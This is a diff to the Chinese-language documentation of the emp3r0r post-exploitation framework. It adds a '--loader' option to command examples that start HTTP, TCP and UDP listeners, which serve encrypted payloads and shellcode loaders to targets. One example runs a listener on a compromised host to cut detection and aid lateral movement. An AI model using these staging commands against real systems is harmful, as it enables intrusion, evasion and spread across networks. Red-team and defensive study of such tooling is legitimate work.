@@ -39,16 +39,16 @@ emp3r0r 框架提供多种协议的监听器，用于提供 payload 服务：
 
 ```bash
 # HTTP 监听器（默认）
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type http
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 
 # 带 Stage 1 预置的 HTTP 监听器（shellcode_stager）
 emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 
 # TCP 监听器
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type tcp
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type tcp
 
 # UDP 监听器
-emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type udp
+emp3r0r-listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type udp
 ```
 
 否则，您可以手动编译它：
@@ -56,7 +56,7 @@ emp3r0r-listener --stager /path/to/agent --port 8080 --key my_secret_key --type 
 ```bash
 cd core/cmd/listener
 go build -o listener
-./listener --stager /path/to/agent --port 8080 --key my_secret_key --type http
+./listener --stager /path/to/agent --loader /path/to/loader.bin --port 8080 --key my_secret_key --type http
 ```
 
 对于 shellcode 多阶段投递，可设置 `EMP3R0R_STAGE1_LOADER=/path/to/loader.bin`（或在独立监听器中使用 `--loader`），使监听器下发 `loader.bin + 加密/压缩 payload` 的组合数据。
@@ -68,7 +68,7 @@ go build -o listener
 在 emp3r0r 控制台中，在已陷落的 agent 上运行监听器：
 
 ```bash
-listener --listener http_aes_compressed --port 8080 --payload /tmp/agent --compression on --passphrase my_secret_key
+listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080 --key my_secret_key --type http
 ```
 
 这样可以直接从已陷落的机器托管 payload，减少检测并提高传输速度，实现横向移动。
